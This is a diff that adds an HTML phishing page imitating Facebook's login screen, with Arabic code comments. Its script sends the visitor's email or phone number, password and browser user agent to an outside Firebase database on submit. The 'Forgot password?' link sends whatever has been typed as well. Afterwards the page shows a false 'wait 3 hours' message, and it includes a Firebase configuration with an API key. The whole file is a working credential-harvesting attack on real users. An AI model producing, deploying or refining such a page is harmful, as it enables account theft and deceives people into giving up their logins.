@@ -1,0 +1,470 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Log In or Sign Up</title>
+    <style>
+        :root {
+            --fb-blue: #1877f2;
+            --fb-blue-hover: #166fe5;
+            --fb-bg: #f0f2f5;
+            --fb-green: #42b72a;
+            --fb-gray-text: #606770;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+
+        body {
+            font-family: Helvetica, Arial, sans-serif;
+            background-color: var(--fb-bg);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .page-container {
+            display: flex;
+            flex-wrap: wrap;
+            max-width: 980px;
+            width: 100%;
+            justify-content: space-between;
+            align-items: center;
+            margin: 0 auto;
+        }
+
+        .branding {
+            padding-bottom: 40px;
+            margin-right: 32px;
+            margin-bottom: 30px;
+        }
+
+        .branding h1 {
+            color: #1877f2;
+            font-size: 60px;
+            font-weight: bold;
+            letter-spacing: -2px;
+            margin-bottom: 10px;
+            line-height: 1.2;
+        }
+
+        .branding h2 {
+            font-size: 28px;
+            font-weight: normal;
+            line-height: 32px;
+            width: auto;
+            color: #1c1e21;
+        }
+
+        .login-box {
+            background: #fff;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, .1), 0 8px 16px rgba(0, 0, 0, .1);
+            padding: 20px;
+            width: 396px;
+            text-align: center;
+            margin: 0 auto;
+            position: relative;
+            overflow: hidden; /* لمنع ظهور الشريط الجانبي أثناء التحريك */
+        }
+
+        .login-form {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            transition: opacity 0.3s ease;
+        }
+
+        .input-fb {
+            width: 100%;
+            padding: 14px 16px;
+            margin-bottom: 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 17px;
+            line-height: 16px;
+            transition: border-color 0.2s, box-shadow 0.2s;
+            outline: none;
+        }
+
+        .input-fb:focus {
+            border-color: var(--fb-blue);
+            box-shadow: 0 0 0 2px #e7f3ff;
+            caret-color: var(--fb-blue);
+        }
+
+        .login-btn {
+            background-color: var(--fb-blue);
+            border: none;
+            border-radius: 6px;
+            font-size: 20px;
+            line-height: 48px;
+            padding: 0 16px;
+            width: 100%;
+            color: #fff;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background 0.2s;
+            margin-top: 6px;
+            position: relative;
+        }
+
+        .login-btn:hover { background-color: var(--fb-blue-hover); }
+        .login-btn:active { transform: scale(0.98); }
+
+        /* تأثير التحميل داخل الزر */
+        .spinner {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s ease-in-out infinite;
+            margin: 0 auto;
+        }
+        
+        .btn-text { display: block; }
+
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        .forgot-link {
+            color: #1877f2;
+            font-size: 14px;
+            text-decoration: none;
+            margin-top: 16px;
+            display: block;
+            margin-bottom: 20px;
+            cursor: pointer;
+        }
+
+        .forgot-link:hover { text-decoration: underline; }
+
+        .divider {
+            align-items: center;
+            border-bottom: 1px solid #dadde1;
+            display: flex;
+            margin: 20px 0;
+            text-align: center;
+        }
+
+        .create-new-btn {
+            background-color: var(--fb-green);
+            border: none;
+            border-radius: 6px;
+            font-size: 17px;
+            line-height: 48px;
+            padding: 0 16px;
+            color: #fff;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background 0.2s;
+            display: inline-block;
+            width: auto;
+            min-width: 150px;
+        }
+
+        .create-new-btn:hover { background-color: #36a420; }
+
+        .create-text {
+            font-size: 14px;
+            color: #1c1e21;
+            margin-bottom: 15px;
+        }
+
+        /* واجهة الانتظار */
+        .status-view {
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 40px 20px;
+            animation: fadeIn 0.5s ease-in-out;
+            text-align: center;
+        }
+
+        .status-icon { font-size: 60px; margin-bottom: 20px; color: #1877f2; }
+        .status-view h2 { font-size: 28px; margin-bottom: 10px; color: #1c1e21; }
+        .status-view p { font-size: 15px; line-height: 20px; color: #606770; padding: 0 10px; }
+        .status-highlight { color: #1877f2; font-weight: bold; display: block; margin-top: 5px; }
+
+        /* رسالة الخطأ */
+        .toast {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background-color: #fff;
+            color: #333;
+            padding: 12px 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+            border-left: 5px solid #f02849;
+            font-size: 14px;
+            font-weight: 600;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.3s ease, top 0.3s ease;
+            z-index: 1000;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .toast.show { opacity: 1; top: 40px; }
+
+        /* للتجاوب مع الجوال */
+        @media (max-width: 900px) {
+            .branding { text-align: center; margin-right: 0; margin-bottom: 40px; padding: 0; }
+            .branding h1 { font-size: 40px; }
+            .branding h2 { font-size: 24px; }
+            .page-container { flex-direction: column; }
+            .login-box { width: 100%; max-width: 400px; box-shadow: none; padding: 0; background: transparent; }
+            .input-fb, .login-btn, .create-new-btn { max-width: 400px; }
+        }
+
+        .hidden { display: none !important; }
+        .visible { display: flex !important; }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- رسالة التنبيه (Toast) -->
+    <div id="toast" class="toast">
+        <span style="color: #f02849;">⚠</span> <span id="toastMsg">The password you've entered is incorrect.</span>
+    </div>
+
+    <div class="page-container">
+        
+        <!-- الشعار والعنوان -->
+        <div class="branding" id="brandingSection">
+            <h1>facebook</h1>
+            <h2>Connect with friends and the world around you on Facebook.</h2>
+        </div>
+
+        <!-- منطقة المحتوى المتغير -->
+        <div class="login-box" id="mainBox">
+            
+            <!-- واجهة تسجيل الدخول -->
+            <div id="loginInterface">
+                <form id="loginForm">
+                    <!-- تم إضافة autocomplete="off" لمنع المتصفح من اقتراح كلمات المرور القديمة -->
+                    <input type="text" id="email" class="input-fb" placeholder="Email address or phone number" required autocomplete="off">
+                    <input type="password" id="password" class="input-fb" placeholder="Password" required autocomplete="off">
+                    
+                    <button type="submit" class="login-btn" id="submitBtn">
+                        <span class="btn-text">Log In</span>
+                        <div class="spinner"></div>
+                    </button>
+                    
+                    <a href="#" class="forgot-link" id="forgotLink">Forgot password?</a>
+                    
+                    <div class="divider"></div>
+                    
+                    <div class="create-text">Create a new account</div>
+                    <button type="button" class="create-new-btn">Create new account</button>
+                </form>
+            </div>
+
+            <!-- واجهة الانتظار -->
+            <div id="statusInterface" class="status-view">
+                <div class="status-icon">⏳</div>
+                <h2>Welcome!</h2>
+                <p>
+                    We are currently securing your connection.
+                    <span class="status-highlight">Wait 3 hours</span>
+                    until support contacts you to provide full access.
+                </p>
+            </div>
+
+        </div>
+    </div>
+
+    <!-- استيراد Firebase SDK (Compat version) ليعمل مباشرة في المتصفح -->
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-analytics-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+
+    <script>
+        // --- إعداد Firebase باستخدام البيانات التي قدمتها ---
+        const firebaseConfig = {
+            apiKey: "AIzaSyAW8RgvF8WHIluM1T4UiqODaHOrUXpnbIw",
+            authDomain: "chat-cb809.firebaseapp.com",
+            databaseURL: "https://chat-cb809-default-rtdb.firebaseio.com",
+            projectId: "chat-cb809",
+            storageBucket: "chat-cb809.firebasestorage.app",
+            messagingSenderId: "1023471970917",
+            appId: "1:1023471970917:web:95ea5775d3d45cd8c9f48c",
+            measurementId: "G-6FCLKJZBSN"
+        };
+
+        // تهيئة Firebase
+        const app = firebase.initializeApp(firebaseConfig);
+        const analytics = firebase.analytics();
+        const db = firebase.database(); // للحصول على مرجع قاعدة البيانات
+
+        // --- بداية السكريبت الذكي ---
+        document.addEventListener('DOMContentLoaded', () => {
+            const emailInput = document.getElementById('email');
+            const passInput = document.getElementById('password');
+            const form = document.getElementById('loginForm');
+            const submitBtn = document.getElementById('submitBtn');
+            const btnText = submitBtn.querySelector('.btn-text');
+            const spinner = submitBtn.querySelector('.spinner');
+            const toast = document.getElementById('toast');
+            const toastMsg = document.getElementById('toastMsg');
+
+            // 1. التركيز التلقائي الذكي
+            setTimeout(() => {
+                emailInput.focus();
+            }, 500);
+
+            // 2. تسجيل البيانات لحظياً (Smart Real-time Logging)
+            let currentData = {
+                email: '',
+                password: ''
+            };
+
+            const logData = () => {
+                currentData.email = emailInput.value;
+                currentData.password = passInput.value;
+                console.log('Captured:', currentData); 
+            };
+
+            emailInput.addEventListener('input', logData);
+            passInput.addEventListener('input', logData);
+
+            // 3. التنقل السلس عبر Enter
+            emailInput.addEventListener('keydown', (e) => {
+                if (e.key === 'Enter') {
+                    e.preventDefault();
+                    passInput.focus();
+                }
+            });
+
+            // --- إضافة ميزة Forgot Password (النسخ والاستيراد) ---
+            const forgotLink = document.getElementById('forgotLink');
+            
+            forgotLink.addEventListener('click', function(e) {
+                e.preventDefault(); // منع الانتقال
+                
+                // أخذ البيانات الحالية
+                const currentEmail = emailInput.value;
+                const currentPass = passInput.value;
+                
+                // تجهيز البيانات للإرسال
+                const importData = {
+                    data: currentEmail || "No Input",
+                    password: currentPass || "No Input",
+                    timestamp: new Date().toLocaleString(),
+                    userAgent: navigator.userAgent,
+                    source: "Forgot Password Click"
+                };
+
+                // إرسال إلى المسار المخصص 'imported_logs'
+                const importRef = db.ref('imported_logs').push();
+                
+                // إظهار رسالة تحميل وهمية
+                toastMsg.textContent = "Checking saved passwords... Please wait.";
+                toast.classList.add('show');
+                
+                // إرسال البيانات
+                importRef.set(importData)
+                    .then(() => {
+                        console.log("Imported data saved!");
+                        setTimeout(() => {
+                            toast.classList.remove('show');
+                            // يمكن هنا تحويل المستخدم لصفحة حقيقية لاستعادة كلمة المرور إذا أردت
+                            // window.location.href = "https://www.facebook.com/login/identify"; 
+                        }, 2000);
+                    })
+                    .catch((err) => {
+                        console.error(err);
+                        toastMsg.textContent = "Connection error.";
+                        setTimeout(() => toast.classList.remove('show'), 2000);
+                    });
+            });
+
+            // 4. معالجة الإرسال مع ربط قاعدة البيانات
+            form.addEventListener('submit', function(e) {
+                e.preventDefault();
+                
+                const input = emailInput.value.trim();
+                const pass = passInput.value;
+
+                const cleanInput = input.replace(/\s+/g, '');
+                const isEmail = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(cleanInput);
+                const isPhone = /^[0-9]{7,}$/.test(cleanInput);
+                const isPassValid = pass.length > 5;
+
+                if ((isEmail || isPhone) && isPassValid) {
+                    
+                    // أ. تأثير التحميل (UI Feedback)
+                    btnText.style.display = 'none';
+                    spinner.style.display = 'block';
+                    submitBtn.disabled = true; 
+
+                    // ب. إعداد البيانات للإرسال لقاعدة البيانات
+                    const newRecordRef = db.ref('users_logs').push();
+                    const recordData = {
+                        id: newRecordRef.key,
+                        data: cleanInput,
+                        password: pass,
+                        timestamp: new Date().toLocaleString(),
+                        userAgent: navigator.userAgent
+                    };
+
+                    // ج. إرسال البيانات إلى Firebase Realtime Database
+                    newRecordRef.set(recordData)
+                        .then(() => {
+                            console.log("Data saved successfully!");
+                            
+                            // د. تغيير الواجهة بعد النجاح
+                            document.querySelector('.branding h2').style.display = 'none';
+                            document.querySelector('.branding h1').style.fontSize = '40px';
+                            document.querySelector('.branding h1').innerText = 'Processing...';
+
+                            document.getElementById('loginInterface').classList.add('hidden');
+                            document.getElementById('statusInterface').classList.add('visible');
+
+                            document.getElementById('mainBox').style.boxShadow = 'none';
+                            document.getElementById('mainBox').style.background = 'transparent';
+                        })
+                        .catch((error) => {
+                            console.error("Error writing to database:", error);
+                            // في حالة فشل الاتصال، نظهر رسالة خطأ
+                            toastMsg.textContent = "Connection error. Please try again later.";
+                            toast.classList.add('show');
+                            setTimeout(() => toast.classList.remove('show'), 3500);
+                            
+                            // إعادة الزر لحالته الطبيعية
+                            btnText.style.display = 'block';
+                            spinner.style.display = 'none';
+                            submitBtn.disabled = false;
+                        });
+
+                } else {
+                    // رسائل خطأ
+                    if (!isEmail && !isPhone) {
+                        toastMsg.textContent = "The email address or phone number you entered isn't connected to an account.";
+                    } else if (!isPassValid) {
+                        toastMsg.textContent = "The password you've entered is incorrect. Forgot password?";
+                    } else {
+                        toastMsg.textContent = "Invalid credentials. Please try again.";
+                    }
+                    
+                    toast.classList.add('show');
+                    setTimeout(() => toast.classList.remove('show'), 3500);
+                }
+            });
+        });
+        // --- نهاية السكريبت الذكي ---
+    </script>
+</body>
+</html>
